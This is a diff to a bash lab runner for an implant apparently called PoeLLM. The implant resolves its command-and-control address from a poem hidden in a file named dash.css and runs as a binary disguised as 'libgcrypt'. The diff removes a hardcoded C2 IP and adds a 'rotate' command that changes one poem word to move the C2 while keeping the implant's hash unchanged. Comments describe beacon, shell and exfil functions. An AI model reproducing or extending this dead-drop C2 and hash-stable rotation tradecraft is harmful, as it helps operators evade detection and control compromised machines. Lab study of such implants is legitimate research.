@@ -2,7 +2,7 @@
 # PoeLLM-implant lab runner for Kali Linux (safe stand-in implant).
 #
 # Wires the whole chain locally so you can watch the real behaviour offline:
-#   1. alias the resolved C2 (92.119.165.74) onto lo (so the beacon is local)
+#   1. alias the resolved C2 (from dash.css) onto lo (so the beacon is local)
 #   2. serve the dead-drop poem on 127.0.0.1:8081
 #   3. start the companion C2 (beacon/shell/update/exfil)
 #   4. run the implant loop, pointed at the local dead drop
@@ -14,22 +14,31 @@
 #   stop          stop everything started by `bg`
 #   status        show what is currently running
 #   resolve       print the resolved C2 and exit
+#   rotate W      change one word in the poem (W = a dictionary word); the C2
+#                 moves and the binary stays byte-for-byte the same
 set -euo pipefail
 cd "$(dirname "$0")"
 
-C2="92.119.165.74"                                   # from the published poem
 SUPPORT="http://127.0.0.1:8081/ejejejdfbbebe/nodejs.org/refs/heads/main/static/dash.css"
 LOG_DIR="./logs"; RUN_DIR="./run"
 mkdir -p "$LOG_DIR" "$RUN_DIR"
 
 say() { echo "[*] $*"; }
 
+# The C2 is whatever the shipped poem resolves to, so rotating the poem
+# (`./run-in-kali.sh rotate <word>`) needs no other change.
+resolve_c2() { python3 -c "import resolver;print(resolver.resolve(open('dash.css').read()))"; }
+
 need_lo_alias() {
-  if ip -o addr show dev lo | grep -q "$C2/32"; then
-    say "$C2 already on lo"
+  local addr; addr="$(resolve_c2)"
+  if ip -o addr show dev lo | grep -q "$addr/32"; then
+    say "$addr already on lo"
+  elif [ "$(id -u)" = 0 ]; then
+    say "aliasing $addr onto lo"
+    ip addr add "$addr/32" dev lo
   else
-    say "aliasing $C2 onto lo (needs sudo)"
-    sudo ip addr add "$C2/32" dev lo
+    say "aliasing $addr onto lo (needs sudo)"
+    sudo ip addr add "$addr/32" dev lo
   fi
 }
 
@@ -48,6 +57,38 @@ case "${1:-fg}" in
   resolve)
     need_lo_alias
     SUPPORT_URL="$SUPPORT" ./libgcrypt --resolve-only
+    ;;
+
+  rotate)
+    word="${2:-}"; anchor="${3:-2}"
+    [ -n "$word" ] || { echo "usage: $0 rotate <word> [anchor 1-4]"; exit 2; }
+    python3 - "$word" "$anchor" <<'PY'
+import hashlib, re, sys
+from pathlib import Path
+import resolver
+
+word, anchor = sys.argv[1], int(sys.argv[2])
+if word not in resolver.DICTIONARY:
+    sys.exit(f"word not in dictionary: {word}")
+RULES = {1: (r"(in the silent hum of[^,]*, )(\w+)", False),
+         3: (r"(beyond the wall of[^,]*, )(\w+)", False),
+         2: (r"(each pulse of .*?)(\w+)(\s+threading)", True),
+         4: (r"(\w+)(\s+of distant servers)", True)}
+pat, pre = RULES[anchor]
+f = Path("dash.css")
+before_c2 = resolver.resolve(f.read_text())
+before = hashlib.sha256(Path("libgcrypt").read_bytes()).hexdigest()
+rep = (lambda m: m.group(1) + word) if not pre else (lambda m: m.group(1) + word + m.group(3))
+new, n = re.subn(pat, rep, f.read_text(), count=1, flags=re.IGNORECASE)
+if not n:
+    sys.exit("anchor pattern did not match")
+f.write_text(new)
+after = hashlib.sha256(Path("libgcrypt").read_bytes()).hexdigest()
+print(f"implant sha256  {before}")
+print(f"implant sha256  {after}   (unchanged: {before == after})")
+print(f"C2              {before_c2} -> {resolver.resolve(new)}")
+PY
+    need_lo_alias          # make the new C2 reachable on lo
     ;;
 
   fg)
@@ -95,5 +136,5 @@ case "${1:-fg}" in
     ;;
 
   *)
-    echo "usage: $0 {fg|bg|supervise|stop|status|resolve}"; exit 2;;
+    echo "usage: $0 {fg|bg|supervise|stop|status|resolve|rotate}"; exit 2;;
 esac
